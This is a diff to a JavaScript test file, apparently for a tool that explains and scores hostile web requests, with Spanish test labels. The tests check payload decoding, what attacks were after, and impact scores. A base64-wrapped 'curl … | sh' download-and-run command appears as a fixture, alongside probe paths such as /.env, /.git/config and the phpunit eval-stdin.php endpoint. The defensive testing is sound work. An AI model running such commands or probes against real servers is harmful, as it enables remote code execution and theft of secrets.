@@ -9,6 +9,7 @@ const { build } = await import(createRequire(`${ui}package.json`).resolve('vite'
 globalThis.localStorage ??= { getItem: () => 'es', setItem() {} }
 globalThis.document ??= { documentElement: { dataset: {}, lang: 'es' }, querySelector: () => null }
 const out = await build({ root: ui, configFile: false, logLevel: 'error', build: { write: false, minify: false, lib: { entry: 'src/explain.ts', formats: ['es'] } } })
+const outImpact = await build({ root: ui, configFile: false, logLevel: 'error', build: { write: false, minify: false, lib: { entry: 'src/impact.ts', formats: ['es'] } } })
 const { explain, worst } = await import(`data:text/javascript;base64,${Buffer.from([out].flat()[0].output[0].code).toString('base64')}`)
 
 let bad = 0
@@ -22,6 +23,12 @@ ok('React2Shell, aunque la viera otra regla', e.name === 'React2Shell' && e.cve.
 ok('abre lo que traía en hex', e.hidden[0] === spy)
 ok('dice qué buscaba', ['AWS', 'SSH', '.env', 'entorno', 'GitHub', 'Docker', 'Billeteras', 'procesador'].every((w) => e.wanted.some((x) => x.includes(w))), e.wanted.join(', '))
 ok('también en base64, dos veces', explain(ask('/', { body: Buffer.from(Buffer.from('curl http://192.0.2.1/a.sh | sh').toString('base64')).toString('base64'), kind: 'rce' })).wanted[0] === 'Descargar un programa y correrlo')
+const { impactOf } = await import(`data:text/javascript;base64,${Buffer.from([outImpact].flat()[0].output[0].code).toString('base64')}`)
+const phpunit = ask('/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php', { method: 'POST' })
+const score = (list, count) => impactOf(list, count).score
+ok('score: mirar no es nada, y un CVE de 10 ya es alto', score([ask('/', { kind: '' })]) === 0 && score([ask('/', { body: flight })]) === 55, [score([ask('/', { kind: '' })]), score([ask('/', { body: flight })])].join())
+ok('score: sube con más CVE y con más solicitudes, no por repetir el mismo', score([ask('/', { body: flight }), phpunit], 2) > score([ask('/', { body: flight }), ask('/', { body: flight })], 2) && score([phpunit], 100) > score([phpunit], 1))
+ok('score: nunca pasa de 100', score(['/.env', '/.git/config', '/wp-login.php', '/phpmyadmin/', '/a.php', '/b.sql'].flatMap((u) => [ask(u)]).concat(phpunit, ask('/', { body: flight }), ...Array.from({ length: 9 }, (_, n) => ask('/x', { kind: `k${n}` }))), 1e9) <= 100)
 ok('de una visita, la que más dice', worst([ask('/.env'), ask('/', { body: flight }), ask('/a')]).e.name === 'React2Shell')
 
 const CASES = [
